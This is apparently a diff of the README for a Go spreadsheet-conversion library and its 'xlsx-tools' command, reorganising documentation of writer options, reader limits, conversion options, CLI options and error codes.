 - **Types.** The writer rules for `DetectNumbers` apply: a plain number such as `12`, `-0.5` or `9.99` becomes a number. These stay text, because Excel would change them: `007` (leading zeros), a number with more than 11 digits, `+5`, a number with spaces, `1e5` and `1,234`. A text of the form `YYYY-MM-DD` or `YYYY-MM-DD HH:MM[:SS[.mmm]]` becomes a date when it is a real date from 1900-03-01. Only `TRUE` and `FALSE` become booleans.
 - A text that starts with `=` is always text, never a formula.
 - `Writer.FreezeRows` 0 means "not set". You cannot switch off the frozen header row with a header. Use `NoHeader`.
 
-### From JSON to .xlsx
+#### From JSON to .xlsx
 
-`JSONToXlsxOptions` has the field `Writer` and these fields:
-
-| Field | Default | Meaning |
-|---|---|---|
-| `Format` | `FormatAuto` | `FormatArray` (`[{...},{...}]`), `FormatNDJSON`, or `FormatAuto`: a first byte `[` means an array. |
-| `ObjectColumns` | the keys of the first object | The columns: `Key`, `Header`, `Type`, `Format`, `Style`, `List`, `ListFormula`, `ListLastRow`. |
-| `ExtraKeys` | `ExtraKeysError` | What to do with a key that the first object does not have. See below. |
-| `Types` | `false` | JSON has its own types, so a string stays text. With `true`, a number in a string becomes a number (`007` stays text), and a column whose first value looks like a date gets the date type. |
-| `MaxRecordBytes` | 16,777,216 | The most bytes of one object. 0 gives the default. The least value is 2. |
-| `SheetOverflow` | `OverflowError` | The same as for CSV. |
+The options are in [JSONToXlsxOptions](#jsontoxlsxoptions).
 
 - The input is UTF-8. A scanner finds each top-level object by counting braces outside strings. A parser reads only that object.
 - The columns come from the first object, in the order of its text. A later object with a key that the first object does not have causes `*ConvertError` with the code `ConvertUnknownKey` and the object number. Thus no value is lost without a message. When the objects differ, set `ObjectColumns`, or set `ExtraKeys` to `ExtraKeysIgnore`.
 - A nested object or array becomes JSON text in its cell. The text is the same as `JSON.stringify` of the parsed value in JavaScript. It has no spaces. The keys that are whole numbers come first, in ascending order. A repeated key keeps its last value. A text that starts with `=` is always text.
 - The header row is bold and frozen, as for CSV.
 
-### Convert errors
-
-The functions return `*ConvertError` for bad CSV or JSON, a bad option or an input limit. Use `errors.As`. `Code` is one of `ConvertBadOption`, `ConvertBadCSV`, `ConvertBadJSON`, `ConvertBadValue`, `ConvertFieldTooLong`, `ConvertTooManyFields`, `ConvertRecordTooBig`, `ConvertTooDeep` and `ConvertUnknownKey`. The code texts (`BAD_OPTION`, `BAD_CSV`, and so on) are the same as in the npm package. `Record` is the number of the CSV record or the JSON object, or 0 when there is none. Reading an .xlsx file can return `*ReadError`. A full sheet returns `*SheetRowLimitError`.
-
-### Memory of the conversions
-
-Each buffer that holds input has a limit:
-
-| What stays in memory | Limit | Error |
-|---|---|---|
-| A piece of the input | 64 KiB | |
-| One CSV field | 32,767 UTF-16 units (an Excel cell) | `ConvertFieldTooLong` (also for an unclosed quote) |
-| One CSV record | 16,384 fields, 33,554,432 UTF-16 units of text, in UTF-8 up to 3 bytes for each unit | `ConvertTooManyFields`, `ConvertRecordTooBig` |
-| The start of a CSV file, for `"auto"` | 65,536 UTF-16 units | The detection uses the characters that it has |
-| One JSON object | 16 MiB (`MaxRecordBytes`), 1,048,576 values (each `{`, `[` and `,` outside a string), 64 levels | `ConvertRecordTooBig`, `ConvertTooDeep` |
-| The parsed fields of one JSON object | 64 bytes for each top-level key, and the text of the values. A record of 16 MiB with very many short keys can use approximately 250 MB. Set `MaxRecordBytes` lower for input that you do not trust | |
-| The text that waits for the destination | 64 KiB | |
-| Rows for the writer | 1 row | |
-
-The reader and the writer keep their own tables. See [Memory of the reader](#memory-of-the-reader) and [Memory](#memory). The buffer of a CSV record and the buffer of a JSON object shrink again after a large one. `XlsToXlsx` holds one row of the source, and the writer holds the rows of its width sample and its styles. Its output follows the number of cells in the source.
-
-### Speed and memory of the conversions
-
-Each test has 1,000,000 rows of 5 columns (a number, three texts and a decimal). The computer is a Windows 10 laptop (AMD Ryzen 5 4600H) with Go 1.27. Each number is one run. Memory is the peak working set of the process. The input files come from `bench/compare/convert.js` of the npm package 0.22.1 (Node.js 26). Run `go run ./bench/convert OPERATION INPUT OUTPUT` to repeat it.
-
-| Conversion | Go seconds | Go peak memory | npm 0.22.1 seconds | npm 0.22.1 peak RSS |
-|---|---|---|---|---|
-| .xlsx to CSV | 3.3 | 13 MB | 7.5 | 130 MB |
-| CSV to .xlsx | 2.7 | 14 MB | 7.3 | 132 MB |
-| .xlsx to NDJSON | 3.4 | 13 MB | 8.1 | 132 MB |
-| NDJSON to .xlsx | 3.3 | 16 MB | 7.9 | 130 MB |
-
-For these inputs, the CSV and NDJSON files from .xlsx are byte for byte the same as the files of the npm package. All parts of the .xlsx files from CSV and NDJSON have the same bytes.
-
-The memory tests convert 200,000 rows in each of the 4 directions. The heap after a full garbage collection stays at 0.6 MB (.xlsx to CSV and JSON) and at 2.1 MB (CSV and JSON to .xlsx). The spread is less than 0.2 MB. In a test, the destination does not accept data. The source then stops at approximately 2,300 rows.
-
-## Command line
+### Command line
 
 The module has a command, `xlsx-tools`. It has no other dependency.
 
@@ -1032,6 +880,265 @@ xlsx-tools sheets orders.xlsx
 - `convert <input> <output>` takes the formats from the extensions. The extensions are `.xlsx`, `.xls`, `.htm`, `.html`, `.xml`, `.csv`, `.tsv` (the delimiter is a tab), `.json`, `.ndjson` and `.jsonl`. `-` is standard input or output. Then you must set `--from` or `--to`. You can convert a workbook file to CSV, JSON or .xlsx. You can convert CSV or JSON to .xlsx. A conversion from a workbook file to .xlsx copies the values of one sheet. A workbook file is .xlsx, .xls, an HTML table file or a SpreadsheetML 2003 file (.xml). It can also be tab-separated text with the name .xls. CSV to JSON is not supported: convert to .xlsx first. The command does not write .xls, HTML or XML files. It finds the format of a workbook input from its first bytes, not from its name. For a `.txt` file with tabs, use `--from xls`.
 - `sheets <input>` prints one line for each sheet: the index, the name and the state, separated by tabs.
 - `--help` and `--version`.
+
+The options and the exit codes are in [Command line options](#command-line-options).
+
+## Reference
+
+### API
+
+| Export | Kind | What it does | Link |
+|---|---|---|---|
+| `CreateFile`, `NewWriter` | Function | Make a writer for one `.xlsx` file. It writes HTML, rows or objects in parts. | [CreateFile and NewWriter](#createfilepath-options-and-newwriteroutput-options) |
+| `Convert` | Function | Writes a small HTML string with tables to one sheet. | [Convert](#convertoutput-html-options) |
+| `Escape` | Function | Escapes one value for the HTML. | [Escape](#escapetext) |
+| `Value`, `Text`, `Number`, `Int`, `Bool`, `Date`, `Empty`, `Formula`, `Link`, `Image` | Type, functions | Make the values of cells and objects. | [Values](#values) |
+| `ReadRows`, `ReadObjects`, `OpenWorkbook`, `OpenWorkbookReader`, `OpenWorkbookStream` | Function | Read a workbook file row by row. | [Read files](#read-files) |
+| `XlsxToCSV`, `XlsxToJSON`, `CSVToXlsx`, `JSONToXlsx`, `XlsToXlsx` and the `...File...` variants | Function | Convert files with streams. | [Convert files](#convert-files) |
+| `LazyFile`, `NewLazyFile` | Type, function | An output file that opens at the first byte. | [Convert files](#convert-files) |
+| `ReadError`, `ConvertError`, `ImageError`, `ChartError`, `SheetRowLimitError`, `WorkbookLimitError` | Error type | The errors of the library. | [Errors](#errors) |
+| `ErrNoTable`, `ErrSheetRowLimit`, `ErrExportStopped` | Error value | Errors that you test with `errors.Is`. | [Errors](#errors) |
+
+### `CreateFile(path, options)` and `NewWriter(output, options)`
+
+`CreateFile` makes the file. If the export fails, `Abort` removes the partial file.
+
+`NewWriter` writes to an `io.Writer`, for example an `http.ResponseWriter`. `Close` does not close this writer. Close it yourself.
+
+| Method | What it does |
+|---|---|
+| `WriteHeader(html string)` | Writes the header rows of the open sheet. Call it one time for each sheet, before the data rows. |
+| `WriteHeaderRows(rows []Row)` | The same as `WriteHeader`, with `Row` values. |
+| `WriteChunk(html string)` | Writes data rows from an HTML fragment that contains `<tr>` elements. |
+| `WriteHTML(input io.Reader)` | The same as `WriteChunk`. It reads the HTML from a reader. |
+| `WriteRows(rows []Row)` | Writes data rows without HTML. |
+| `WriteSeq(rows iter.Seq[Row])` | Writes data rows from an iterator. |
+| `AddSheet(name string, options ...SheetOption)` | Completes the open sheet and starts a new sheet. Before the first row, it gives a name to the first sheet. |
+| `AddImage(source ImageSource, cell string, options ...ImageOption)` | Puts a picture with a fixed size on the open sheet. See [Pictures](#pictures). |
+| `AddChart(cell string, chart Chart)` | Puts a chart with a fixed size on the open sheet. See [Charts](#charts). |
+| `Close() (Result, error)` | Completes the file. Call it one time, after the last row. |
+| `Abort(cause error) error` | Stops the export. Removes the partial file of `CreateFile`. If the output has a `CloseWithError` method, for example `*io.PipeWriter`, `Abort` calls it with `cause`. The reader then gets the error, not a complete file. Without a cause, the reader gets `ErrExportStopped`. |
+| `RowCount() int` | The number of rows in the open sheet, with the header rows. |
+| `RemainingRows() int` | The number of rows that the open sheet can still hold. |
+
+When a method returns an error, the writer stops the export. The next calls return an error.
+
+`Options`:
+
+| Field | Default | What it does |
+|---|---|---|
+| `SheetName` | `"Sheet1"` | The name of the first sheet. |
+| `ColumnWidths` | none | The width of each column of the first sheet, in characters, from column A. For example `[]float64{8, 40}`. Each width is more than 0 and not more than 255. With this field, the writer does not calculate the widths and does not hold back rows. Columns after the last width get the Excel default width. |
+| `Columns`, `FreezeRows`, `AutoFilter`, `MaxRowHeight` | none | See [Sheet layout](#sheet-layout). |
+| `WidthSampleRows` | `1000` | The number of rows that the writer uses to calculate the column widths, when you do not set `ColumnWidths`. The writer also stops holding rows at 131,072 cells or at 1,048,576 characters of text. |
+| `ExpectedRows` | `0` | The number of data rows that you expect. If this number is more than the sheet limit, `NewWriter` fails before it writes data. |
+| `MaxRows` | `1048576` | The maximum number of rows in each sheet. Use a smaller value to test the limit. |
+| `DetectNumbers` | `false` | Converts plain number text such as `1234.5` in body cells to numbers. Text with a leading zero (`007`) or more than 11 digits stays text. |
+| `Location` | `time.Local` | The time zone for a `time.Time` value, and for date text with an offset such as `Z`. Use `time.UTC` to keep UTC times. |
+| `Logger` | none | A function that receives progress messages. The writer does not write to the console. |
+| `ResolveImage` | none | A function `func(src string) (ImageSource, error)` that gives the picture for an HTML `<img src>` that is not a `data:` URI. Return `nil, nil` to skip the picture. The writer calls it one time for each different `src`. |
+| `TempDir` | the system temporary folder | The folder for the temporary files of the pictures. |
+| `MaxImageBytes` | 16 MiB | The maximum size of one picture. The writer skips a bigger picture. The maximum value is 4,000,000,000. |
+| `MaxImages` | `100000` | The maximum number of pictures that the writer tries to place, with the skipped pictures. More pictures stop the export. |
+| `MaxImageFiles` | `10000` | The maximum number of different pictures. The maximum value is 60,000. More stop the export. |
+| `MaxImageTotalBytes` | 1 GiB | The maximum total size of the different pictures. The maximum value is 4,000,000,000. More stop the export. |
+| `OnImageError` | `ImageErrorSkip` | `ImageErrorSkip` skips a bad picture. `ImageErrorStop` stops the export with an `*ImageError`. |
+
+#### `AddSheet(name, options...)`
+
+Completes the open sheet and starts a new sheet. See [More than one sheet](#more-than-one-sheet).
+
+| Option | What it does |
+|---|---|
+| `AtPosition(n)` | Sets the tab position, from 0. The default is after the last tab. |
+| `WithExpectedRows(n)` | Gives the number of data rows that you expect in this sheet. |
+| `WithColumnWidths(8, 40)` | Sets the width of each column of this sheet, in characters, from column A. |
+| `WithColumns`, `WithFreezeRows`, `WithAutoFilter`, `WithMaxRowHeight` | Set the layout of this sheet. See [Sheet layout options](#sheet-layout-options). |
+
+#### Sheet layout options
+
+| Field | Default | What it does |
+|---|---|---|
+| `Columns` | none | Settings for each column, from column A. `Width` is the width in characters, from more than 0 to 255. `0` gives no width. `Wrap: xlsx.WrapOff` keeps the text on one line, and the text does not make the row higher. `VerticalAlign` is `"top"`, `"center"` or `"bottom"`. |
+| `ColumnWidths` | none | The width of each column, from column A. A `Width` in `Columns` replaces the same entry. |
+| `FreezeRows` | `0` | The number of top rows that stay on the screen when you scroll. Use the number of header rows. |
+| `AutoFilter` | `false` | Adds filter buttons to the last header row. The filter covers all columns and all rows of the sheet. |
+| `MaxRowHeight` | `409.5` | The maximum row height in points, from 15 to 409.5. `0` gives the default. |
+
+For a new sheet, use `WithColumns`, `WithColumnWidths`, `WithFreezeRows`, `WithAutoFilter` and `WithMaxRowHeight` in `AddSheet`. If you call `AddSheet` before the first row, the first sheet keeps the fields of `Options` that `AddSheet` does not set. `WithAutoFilter(false)` and `WithFreezeRows(0)` turn off the fields of `Options`.
+
+#### Cell input
+
+`WriteRows`, `WriteSeq` and `WriteHeaderRows` take `Row` values. A `Row` has `Cells`. Each `Cell` has these fields:
+
+| Field | What it does |
+|---|---|
+| `Value` | The value of the cell. See [Values](#values). |
+| `Type` | `TypeText`, `TypeNumber`, `TypeDate`, `TypeDateTime` or `TypeBoolean`. See [Numbers and dates](#numbers-and-dates). |
+| `Colspan`, `Rowspan` | Merge cells. See [Merged cells](#merged-cells). |
+| `Style` | A `Style`. The fields are `BackgroundColor`, `TextAlign`, `FontSize`, `FontWeight`, `Color`, `BorderColor`, `BorderStyle`, `NumberFormat`, `Wrap`, `VerticalAlign` and `Underline`. See [Styles](#styles). |
+| `Formula` | A formula text. See [Formulas](#formulas). |
+| `Link` | A link. See [Links](#links). |
+| `List`, `ListFormula`, `ListLastRow` | A dropdown list. See [Dropdown lists](#dropdown-lists). |
+| `Image` | A picture. See [Pictures](#pictures). |
+
+`ObjectColumn` has `Key`, `Header`, `Type`, `Format`, `Style`, `List`, `ListFormula` and `ListLastRow`. See [Write objects](#write-objects).
+
+#### `Convert(output, html, options)`
+
+Converts all tables in an HTML string to one sheet. If the HTML has no table, `Convert` returns `ErrNoTable`. The full HTML string stays in memory. For large exports, use `NewWriter`.
+
+#### `Escape(text)`
+
+Replaces `&`, `<`, `>`, `"` and `'` with HTML entities. Use it on each value that you put into the HTML.
+
+#### `AddChart(cell, chart)`
+
+`AddChart(cell string, chart Chart) error` puts a chart with a fixed size on the open sheet. The cell is the top left corner, for example `"F2"`.
+
+| Field of `Chart` | Meaning |
+|---|---|
+| `Type` | `ChartColumn`, `ChartBar`, `ChartLine` or `ChartPie`. Required. |
+| `Grouping` | `ChartClustered` (default) or `ChartStacked`. Only for `ChartColumn` and `ChartBar`. |
+| `Width`, `Height` | The size in CSS pixels, from 1 to 65,535. 0 means the default, 480 by 288. |
+| `OffsetX`, `OffsetY` | The distance from the top left corner of the cell, in pixels. 0 to 65,535. The offset stays inside the cell. |
+| `DataSheet` | The sheet that holds the data, without regard to case. The default is the open sheet. |
+| `Categories`, `CategoriesKey` | The category labels. Set one of them. They have the same forms as `Values` and `Key` of a series. |
+| `Series` | The series. Each `ChartSeries` has `Values` or `Key`, and optional `Name` and `Color`. |
+| `Title`, `XAxisTitle`, `YAxisTitle` | Texts of 255 characters at most (UTF-16 units). `XAxisTitle` is for the category axis. |
+| `Legend` | `LegendRight` (default), `LegendBottom`, `LegendTop`, `LegendLeft` or `LegendNone`. |
+| `DataLabels` | `LabelsValue` shows the values. `LabelsPercent` shows percentages, and is only for `ChartPie`. |
+| `NumberFormat` | The number format of the value axis. A pie chart uses it for the labels. |
+| `NoGridlines` | `true` removes the major gridlines of the value axis. |
+| `NoMarkers` | `true` removes the markers of a `ChartLine` chart. |
+
+#### `AddImage(source, cell, options...)`
+
+Puts a picture with a fixed size at a cell of the open sheet. See [Pictures](#pictures).
+
+| Item | What it does |
+|---|---|
+| `ImageBytes(data)`, `ImageFile(path)`, `ImageReader(reader)`, `ImageDataURI(uri)` | Make an `ImageSource`. |
+| `Image(source)` | Makes the picture value for `Cell.Image` and for `WriteObjects`. |
+| `.WithSize(width, height)`, `.WithAlt(text)` | Set the size in CSS pixels and the alt text of an `Image` value. A size of 0 means "not set". |
+| `WithImageSize(width, height)`, `WithImageOffset(x, y)`, `WithImageAlt(text)` | The options of `AddImage`. The offset stays inside the cell. |
+
+### Read options
+
+| Option | Default | Meaning |
+|---|---|---|
+| `Sheet` | the first sheet | `SheetByName(name)` or `SheetByIndex(index)`. An unknown sheet causes an error that lists the names. |
+| `SerialDates` | `false` | With `true`, a number with a date format stays a number. |
+| `Location` | `time.Local` | The time zone of a date. The same meaning as `Options.Location` of the writer, so write and read give the same time. |
+| `BlankRows` | `false` | With `true`, rows that are not in the file come as rows without values, so `Number` has no gaps. HTML and tab-separated text have no gaps. |
+| `NoTypes` | `false` | HTML tables and tab-separated text only. With `true`, each cell is text. The default gives numbers, `TRUE` and `FALSE`, and ISO dates. See [the rules](#read-html-tables-spreadsheetml-and-tab-separated-text). |
+| `MaxSharedStringBytes` | 268,435,456 | The limit for the shared string table. See below. 0 gives the default. |
+| `HeaderRow` | the first row with a value | `Objects` and `ReadObjects` only. The row number of the header. |
+| `Formulas` | `false` | With `true`, a formula cell of an `.xlsx` or SpreadsheetML sheet gives a formula value with the formula text and the saved result. See [Read formulas](#read-formulas). |
+
+The limits for the inflated bytes, for the size of the source, for the cell text and for the cell slots are not in `ReadOptions`. They apply to a whole workbook. Pass `WithMaxUncompressedBytes(limit)`, `WithMaxSourceBytes(limit)`, `WithMaxTextBytes(limit)` or `WithMaxCells(limit)` to `OpenWorkbook`, `OpenWorkbookReader` or `OpenWorkbookStream`. `ReadRows` and `ReadObjects` take them as last arguments. The limit for the inflated bytes is one budget of real inflated bytes for all zip entries of one open workbook. For an `.xls` file, it counts the bytes that the reader reads from the compound file streams. For an HTML, SpreadsheetML or tab-separated file, it counts the bytes that the reader reads from the file, in all passes. It counts the real bytes, not the sizes in the zip headers, because the sender of a file controls those sizes. A zip entry with a header size above the remaining budget fails at once. Past the budget, the reader stops with `CodeLimit`. A budget of 0 is valid: it refuses every entry that has data. Without the option, there is no limit. Use it for files from users.
+
+`WithMaxSourceBytes(limit)` limits the size of the source for every kind of source: a path, an `io.ReaderAt` and a stream. The copy of a stream to the temporary file stops at the limit, the reader removes the file and the error code is `CodeLimit`. Without the option, there is no limit. A stream source can fill the disk, so set the option on a server that reads files from users.
+
+`WithMaxTextBytes(limit)` limits the total text that the workbook gives out. It counts the UTF-8 bytes of each text cell each time a row gives the cell out. A text cell is a shared string, inline text, the text of a formula or an error text. One counter serves all `Rows` calls of one open workbook, also from different goroutines. A shared string that many cells use counts for each cell. Past the limit, the reader stops with `CodeLimit` and a message that names `MaxTextBytes`. Without the option, there is no limit. `WithMaxUncompressedBytes` counts stream bytes only. It cannot stop a small file with 64,000 cells that point to one string of 32,767 characters. The reader gives out 2.1 billion characters of it. Set `WithMaxTextBytes` on a server that reads files from users.
+
+`WithMaxTextChars(limit)` is the same limit in UTF-16 code units. This is the unit of the option `maxTextChars` of the npm package and of the command option `--max-text-chars`. It costs one scan of each text cell. `WithMaxTextBytes` costs one addition for each text cell. A text of only ASCII characters has the same size in both units. Use the last one of the two options that you pass.
+
+`WithMaxCells(limit)` limits the cell slots that the workbook gives out. See [Read HTML tables, SpreadsheetML and tab-separated text](#read-html-tables-spreadsheetml-and-tab-separated-text).
+
+### Values
+
+The writer and the reader use one `Value` type. Use `Kind()`, `AsText`, `AsNumber`, `AsBool`, `AsTime` and `AsFormula` to read it.
+
+| Make a value | Kind | Read with | Excel cell |
+|---|---|---|---|
+| `Text(string)` | `ValueText` | `AsText` | Text. |
+| `Number(float64)`, `Int(int64)` | `ValueNumber` | `AsNumber` | A number. |
+| `Bool(bool)` | `ValueBoolean` | `AsBool` | TRUE or FALSE. |
+| `Date(time.Time)` | `ValueDate` | `AsTime` | A date. Excel shows it with the number format of the cell or the column. |
+| `Empty()` | `ValueEmpty` | `Kind()` | An empty cell. The zero `Value` is also empty. |
+| `Formula(text)` with `WithResult`, `WithArray` | `ValueFormula` | `AsFormula` | A live formula. See [Read formulas](#read-formulas). |
+| `Link(url)` with `WithText`, `Image(source)` | | | A link or a picture, in `WriteObjects`. |
+
+What the reader gives for each cell:
+
+| In the file | You get |
+|---|---|
+| Text (shared, inline or formula text) | `ValueText` |
+| Number | `ValueNumber` |
+| Number with a date or time format | `ValueDate` (a `time.Time`), or `ValueNumber` with `SerialDates` |
+| `TRUE` or `FALSE` | `ValueBoolean` |
+| Error such as `#DIV/0!` | `ValueText` with the error text |
+| Formula | The result that the file saved. With `Formulas`, a `ValueFormula` value. See [Read formulas](#read-formulas). |
+| Empty cell | `ValueEmpty` |
+| SpreadsheetML `Number`, `String`, `Boolean`, `DateTime`, `Error` | A number (a date with a date style), text, a boolean, a date (`SerialDates` gives the serial number), text |
+| HTML and tab-separated text | Text, or a typed value. See [the rules](#read-html-tables-spreadsheetml-and-tab-separated-text). |
+
+A time without a date gives a `time.Time` on 1899-12-30. The 1904 date system works. The reader decodes `_x000D_` escapes and the 5 XML names and numeric references. It does not accept a DTD or custom entities. A text that is not valid UTF-8 gets the character U+FFFD for each wrong byte.
+
+A `Text` value from a shared string points into the shared string table. If you keep it, you keep a chunk of approximately 64 KiB of the table. Copy the text with `strings.Clone` to avoid this.
+
+### Conversion options
+
+#### `XlsxToCSVOptions`
+
+`XlsxToCSVOptions` embeds `ReadOptions` (`Sheet`, `SerialDates`, `Location`, `BlankRows`, `MaxSharedStringBytes`) and has these fields:
+
+| Field | Default | Meaning |
+|---|---|---|
+| `Delimiter` | `,` | One character. It cannot be `"`, CR or LF. |
+| `EOL` | `"\r\n"` | `"\r\n"` (RFC 4180) or `"\n"`. |
+| `BOM` | `false` | `true` writes the UTF-8 byte order mark, so that Excel opens the file as UTF-8. |
+| `EscapeFormulas` | `false` | `true` puts a `'` before a text that starts with `=`, `+`, `-`, `@`, a tab or a CR. |
+
+#### `XlsxToJSONOptions`
+
+`XlsxToJSONOptions` embeds `ReadOptions` and has these fields:
+
+| Field | Default | Meaning |
+|---|---|---|
+| `Format` | `FormatJSON` | `FormatJSON` is one array of objects, written as `[\n{...},\n{...}\n]`. `FormatNDJSON` is one object on each line. |
+| `Rows` | `RowsAsObjects` | `RowsAsObjects` uses the header row for the keys. `RowsAsArrays` writes the values of each row as an array. |
+| `HeaderRow` (in `ReadOptions`) | the first row with a value | The row number of the header row. |
+
+#### `CSVToXlsxOptions`
+
+`CSVToXlsxOptions` has the field `Writer` (the writer `Options`: `SheetName`, `ColumnWidths`, `FreezeRows`, `MaxRows`, `Location`, and so on). `Writer.DetectNumbers` is not used, because `NoTypes` sets it. The other fields are:
+
+| Field | Default | Meaning |
+|---|---|---|
+| `Delimiter` | `"auto"` | One character, or `"auto"`. `"auto"` counts `,`, `;`, tab and `\|` outside quotes in the first line (65,536 characters at most) and takes the most frequent. With no match, it uses a comma. |
+| `Encoding` | `"utf8"` | Also `"latin1"` and `"utf16le"`. The parser drops a byte order mark at the start. |
+| `NoHeader` | `false` | By default, the first record is the header row. It is bold and frozen (`FreezeRows: 1`, unless you set `Writer.FreezeRows`). |
+| `NoTypes` | `false` | By default, numbers, dates and `TRUE` and `FALSE` get types. With `true`, all cells are text. |
+| `SheetOverflow` | `OverflowError` | `OverflowError` returns `*SheetRowLimitError` when a sheet is full. `OverflowNewSheet` continues on `Sheet1 (2)`, `Sheet1 (3)` and so on, and repeats the header row. |
+| `KeepEmptyLines` | `false` | By default, lines without any character are not rows. `""` is not an empty line. |
+
+#### `JSONToXlsxOptions`
+
+`JSONToXlsxOptions` has the field `Writer` and these fields:
+
+| Field | Default | Meaning |
+|---|---|---|
+| `Format` | `FormatAuto` | `FormatArray` (`[{...},{...}]`), `FormatNDJSON`, or `FormatAuto`: a first byte `[` means an array. |
+| `ObjectColumns` | the keys of the first object | The columns: `Key`, `Header`, `Type`, `Format`, `Style`, `List`, `ListFormula`, `ListLastRow`. |
+| `ExtraKeys` | `ExtraKeysError` | What to do with a key that the first object does not have. See below. |
+| `Types` | `false` | JSON has its own types, so a string stays text. With `true`, a number in a string becomes a number (`007` stays text), and a column whose first value looks like a date gets the date type. |
+| `MaxRecordBytes` | 16,777,216 | The most bytes of one object. 0 gives the default. The least value is 2. |
+| `SheetOverflow` | `OverflowError` | The same as for CSV. |
+
+#### `XlsToXlsxOptions`
+
+`XlsToXlsxOptions` embeds `ReadOptions` (`Sheet`, `SerialDates`, `Location`, `MaxSharedStringBytes`) and has these fields:
+
+| Field | Default | Meaning |
+|---|---|---|
+| `Writer` | none | The `Options` of the writer, for example `SheetName`, `MaxRows` and `ColumnWidths`. `DetectNumbers` has no effect. |
+| `NoHeader` | `false` | By default, the first row is the header row. It is bold, and it stays on the screen when you scroll. |
+| `SheetOverflow` | `OverflowError` | `OverflowNewSheet` continues on a new sheet and repeats the header row. |
+| `Open` | none | `WithMaxUncompressedBytes`, `WithMaxSourceBytes`, `WithMaxTextBytes` and `WithMaxCells`. |
+
+### Command line options
 
 | Option | Meaning |
 |---|---|
@@ -1051,121 +1158,236 @@ xlsx-tools sheets orders.xlsx
 
 Exit codes: 0 done, 1 conversion error, 2 usage error. The command prints the message and the code to standard error, for example `xlsx-tools: error: ... [BAD_CSV]`. It prints no stack trace. When the reader of standard output closes early (`| head`), the command stops and exits with 0. The command ignores SIGPIPE for this purpose.
 
-## Numbers and dates
+### Differences from the npm package
 
-By default, each value is text. To make numbers, dates and true/false values that Excel can calculate with, give the type in the header.
+The two libraries write the same sheet XML and read the same rows. These parts differ.
 
-```go
-header := `<tr>
-	<th>Item</th>
-	<th data-type="number" data-format="#,##0.00">Amount</th>
-	<th data-type="date" data-format="dd mmm yyyy">Date</th>
-	<th data-type="boolean">Paid</th>
-</tr>`
-if err := writer.WriteHeader(header); err != nil {
-	return err
-}
-```
-
-| Attribute | On a header cell (`<th>`) | On a body cell (`<td>`) |
+| Part | Go | npm |
 |---|---|---|
-| `data-type` | Sets the type of all cells in the column. | Sets the type of this cell. It has priority over the column type. |
-| `data-format` | Sets the Excel number format of the column. | Sets the number format of this cell. |
-| `data-value` | Not used. | The value for Excel. The text in the cell is only for the web page. |
+| Cell values | One `Value` type with kinds and the functions `Text`, `Number`, `Int`, `Bool`, `Date`, `Empty`. | JavaScript values: `string`, `number`, `boolean`, `Date`, `null`. |
+| Rows from an iterator | `WriteSeq` takes an `iter.Seq[Row]`. | `writeRows` takes an array. |
+| Text limit of the reader | `WithMaxTextBytes` counts UTF-8 bytes. `WithMaxTextChars` counts UTF-16 units, as in npm. | `maxTextChars` counts UTF-16 units. |
+| Reader limits of the text formats | The units are bytes. | The units are characters. |
+| Keys of objects | Without `Columns`, the keys of the first object are in alphabetical order. | The keys keep their order. |
+| CSV output | A number, a date or a boolean gets quotes when its text contains the delimiter. | No quotes. |
+| A lone UTF-16 surrogate in an `.xls` string | U+FFFD. | JavaScript keeps it. |
+| Row queue | None. The reader gives each row to your loop at once. | A queue with a pause at 1,048,576 cell slots. |
+| Output file of a conversion | `LazyFile` opens the file at the first byte. | The functions open the output at the first row. |
+| End of the writer | `Abort(cause)` calls `CloseWithError` on the output when it has this method. | `abort(error)` destroys the stream. |
+| Goroutines | One writer for one goroutine. The writer has no lock. | Not applicable. |
+| Media parts of the file | Deflate level 1. | Not applicable. |
+| Width sample | 35 MB at most. | 25 MB at most. |
 
-| Type | Accepted text |
-|---|---|
-| `number` | `1234.5`, `-3`, `1,299.50` |
-| `date` | `2026-12-05`, or ISO 8601 with a time |
-| `datetime` | `2026-12-05 14:30`, `2026-12-05T14:30:00Z` |
-| `boolean` | `true`, `false`, `yes`, `no`, `1`, `0` |
-| `text` | All text. Use it for IDs such as `007`. |
+### Errors
 
-- **Text that does not match the type stays text.** The export does not fail.
-- **Use `data-value` for formatted text.** For `$1,299.50`, write `<td data-value="1299.5">$1,299.50</td>`.
-- **Dates before 1 March 1900 stay text.** Excel shows these dates incorrectly.
-- **A date without a format** gets `yyyy-mm-dd`. A date and time without a format gets `yyyy-mm-dd hh:mm:ss`.
+The code texts (`BAD_OPTION`, `BAD_CSV`, and so on) are the same as in the npm package. Match on `Code`, not on the message. The command line prints the code in brackets. See [Command line options](#command-line-options).
 
-## Styles
+| Class | Code | Cause | What to do |
+|---|---|---|---|
+| **Read** (`*ReadError`, use `errors.As`) | | | |
+| | `CodeNotZip` | A file that is none of the formats. The message is "The file is not a workbook." | Check the file. |
+| | `CodeBadZip` | The CRC-32 of a zip entry that the reader reads to the end does not match. This includes the rest of a sheet after `</sheetData>`. If your loop stops early, the reader does not check the rest of the entry. | Get the file again. |
+| | `CodeBadXLS` | A damaged compound file or a damaged BIFF record. Also a sheet that runs past its byte range, and a source sheet name that `.xlsx` cannot hold in `XlsToXlsx`. | Get the file again. Set `Writer.SheetName` for the name. |
+| | `CodeEncrypted` | An `.xls` or `.xlsx` file with a password. | Remove the password in Excel. |
+| | `CodeMissingPart` | A compound file with no Workbook stream. | Check the file. |
+| | `CodeBadXML` | A SpreadsheetML file that is not valid, a DOCTYPE, or an entity. A surrogate reference with no pair, or a NUL character in SpreadsheetML. An HTML file that ends inside a comment, a declaration, a `<script>` or `<style>` element, a `<plaintext>` element or a quoted value. An XML token that is past the limit. A bad source name of an `.xlsx` or SpreadsheetML file in `XlsToXlsx`. | Check the file. |
+| | `CodeBadValue` | A value that the format does not allow. Examples: a shared formula without a master before it, a bad `ref`, a bad shared index, a bad array range. Also more rows in a sheet than the limit. | Check the file. |
+| | `CodeLimit` | A reader limit. Examples: more than 256 levels of XML, 16 levels of tables, 256 attributes, more than 4,096 sheets, or 65,536 styles. Also a sheet name over 1,024 bytes, a relationship attribute over 4,096 bytes, or a read past `WithMaxCells`. See [Limits](#limits). | Set the limit higher, or reject the file. |
+| | `CodeUnsupported` | An XML file that is not SpreadsheetML, or an HTML page with no table. The main page of an Excel web page with frames. UTF-32 text or an unknown text encoding. Comma-separated text, with a hint for `CSVToXlsx`. Excel 5.0 or 95 (BIFF5), or Excel 2.x to 4.x, with a message to save the file as `.xlsx`. `Rows` of a chart sheet or a macro sheet. A cell for a row that the reader already gave, with more rows between than the sort window holds. | Open the file in Excel and save it as `.xlsx`. For CSV, use `CSVToXlsx`. |
